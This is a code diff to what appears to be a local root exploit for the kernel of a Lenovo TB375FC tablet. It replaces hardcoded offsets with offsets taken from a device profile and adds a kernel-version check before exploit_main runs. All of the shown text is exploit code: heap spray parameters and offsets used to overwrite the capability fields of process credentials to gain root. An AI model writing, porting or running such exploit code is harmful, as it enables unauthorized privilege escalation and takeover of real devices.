@@ -39,7 +39,7 @@
 #define SPRAY_LEN 1664UL
 #define SPRAY_PAIRS 24
 
-/* Lenovo TB375FC 6.1.172 kernel constants (see lenovo_constants.h). */
+/* Kernel offsets come from the profile (see lenovo_runtime.h). */
 #include "lenovo_runtime.h"
 
 #define SIGNAL_REQ    SIGNAL_STRUCT_SIZE
@@ -1972,8 +1972,10 @@ static int exploit_main(int argc, char **argv)
             long dl;
             int caponly = getenv("CAPONLY") ? atoi(getenv("CAPONLY")) : 0;
             static const unsigned long long zoff[5] = { 0x04, 0x0c, 0x14, 0x1c, 0x24 };
-            static const unsigned long long foff[10] = {
-                0x28, 0x2a, 0x30, 0x32, 0x38, 0x3a, 0x40, 0x42, 0x48, 0x4a
+            unsigned long long foff[10] = {
+                CRED_CAP_INH, CRED_CAP_INH + 2, CRED_CAP_PRM, CRED_CAP_PRM + 2,
+                CRED_CAP_EFF, CRED_CAP_EFF + 2, CRED_CAP_BSET, CRED_CAP_BSET + 2,
+                CRED_CAP_AMB, CRED_CAP_AMB + 2
             };
 
             printf("[rw] caponly=%d rootw=%d\n", caponly, getenv("ROOTW") ? 1 : 0);
@@ -2424,6 +2426,11 @@ static int exploit_main(int argc, char **argv)
 int main(int argc, char **argv)
 {
     lenovo_profile_init();
+    if (lenovo_profile_check_kernel() != 0) {
+        printf("ROOT FAIL\n");
+        fflush(stdout);
+        return 2;
+    }
     int r = exploit_main(argc, argv);
 
     if (r != 0) {
